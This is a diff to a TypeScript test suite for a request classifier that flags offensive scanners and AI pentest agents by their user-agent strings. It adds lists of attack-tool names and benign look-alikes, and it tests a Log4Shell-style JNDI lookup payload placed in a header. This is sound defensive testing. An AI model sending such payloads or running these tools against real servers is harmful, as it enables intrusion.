@@ -8,6 +8,22 @@ import { quickest } from "./helpers.js";
 const asked = (target: string, headers: Record<string, string> = {}, method = "GET") => signsOf({ method, target, headers: new Headers({ "user-agent": "Mozilla/5.0", ...headers }) });
 const names = (target: string, headers: Record<string, string> = {}, method = "GET") => asked(target, headers, method).map((found) => found.sign);
 
+/** Programs made for breaking in, each as it says so itself where nobody has told it to say something else. php/test/vectors.mjs reads both lists too. */
+const TOOLS = [
+    "sqlmap/1.8#stable (https://sqlmap.org)", "Fuzz Faster U Fool v2.1.0-dev", "gobuster/3.6", "feroxbuster/2.10.3", "Wfuzz/3.1.0", "WPScan v3.8.25 (https://wpscan.com/wordpress-security-scanner)",
+    "Mozilla/5.00 (Nikto/2.1.6) (Evasions:None) (Test:Port Check)", "Nuclei - Open-source project (github.com/projectdiscovery/nuclei)", "Mozilla/5.0 (Hydra)", "Mozilla/4.0 (Hydra)", "Mozilla/5.0 zgrab/0.x",
+    "masscan/1.3 (https://github.com/robertdavidgraham/masscan)", "Mozilla/5.0 (compatible; Nmap Scripting Engine; https://nmap.org/book/nse.html)",
+    "ARTEX/0.7.3", "ARTEX-Assessment/1.0 (run=ab-12)", "artex-enrich/1.0", "artex-agent", "artex-judge-7f3a", "antifox-enrich/1.0", "ScopeWeaver/1.2", "Mozilla/5.0 (spa-api-recon spider)", "ReconProbe/1.0",
+    "HexStrike-AI/6.0", "HexStrikeAI", "HexStrike-HTTP-Framework/1.0", "HexStrike-BrowserAgent/1.0", "Mozilla/5.0 (Compatible Exploit)", "CyberStrikeAI/1.0", "CyberStrikeAI-WebShell/1.0", "PentAGI/1.4",
+    "RedAmon/2.0", "RedAmon-AISurfaceRecon/1.0", "BugtraceAI/1.0", "numasec", "numasec-appsec-probe/0.4",
+];
+/** Names that others have as well: a company called so, an app for people who hike, a library that any kind of agent is made with, an app on a telephone that happens to be called like a tool. */
+const NO_TOOLS = [
+    "ArtexMonitor/1.0", "Artex-Shop/2.0", "Artex Uptime 2.1", "Mozilla/5.0 (compatible; artex.example)", "Cairn/3.2 CFNetwork/1568 Darwin/24.0", "norma/0.4", "norma/0.9", "Norma/5.2.1 CFNetwork/1568.100.1 Darwin/24.0.0",
+    "CyberStrike Magazine Reader/1.0", "Hydra/5 CFNetwork/1568.100.1 Darwin/24.0.0", "hydra-client/2.0", "Hydra Host Monitor", "Nuclei/2.1 CFNetwork/1568.100.1 Darwin/24.0.0", "Nuclei/3.0 (Android 15; Pixel 9) okhttp/4.12.0",
+    "Artex/3.2 CFNetwork/1568.100.1 Darwin/24.0.0", "azure-toolkit/1.0", "httpx - Open-source project (github.com/projectdiscovery/httpx)", "python-httpx/0.28.1", "curl/8.11.0", "Go-http-client/2.0",
+];
+
 describe("what is told of a query", () => {
     it("leaves out what opens a door or is somebody's own, and keeps what shows a hunt", () => {
         const all: [string, string][] = [
@@ -196,11 +212,10 @@ describe("what something hunting for a way in shows", () => {
     });
 
     it("knows a program made for breaking in by the name it gives itself, and a known exploit in any header", () => {
-        for (const name of ["sqlmap/1.7", "ARTEX/0.7.3", "ARTEX-Assessment/1.0", "HexStrike-AI/6.0", "HexStrikeAI", "CyberStrikeAI/1.0", "ScopeWeaver/1.2", "spa-api-recon/1.0", "reconprobe/1.0", "PentAGI/1.4"]) {
+        for (const name of TOOLS) {
             expect(names("/", { "user-agent": name }), name).toEqual(["tool"]);
         }
-        // Names that others have as well: a company called so, an app for people who hike, a library for any kind of agent.
-        for (const name of ["ArtexMonitor/1.0", "Artex Uptime 2.1", "Mozilla/5.0 (compatible; artex.example)", "Cairn/3.2 CFNetwork/1568 Darwin/24.0", "norma/0.9", "CyberStrike Magazine Reader/1.0"]) {
+        for (const name of NO_TOOLS) {
             expect(names("/", { "user-agent": name }), name).toEqual([]);
         }
         expect(names("/", { "x-api-version": "${jndi:ldap://x/a}" })).toEqual(["exploit"]);
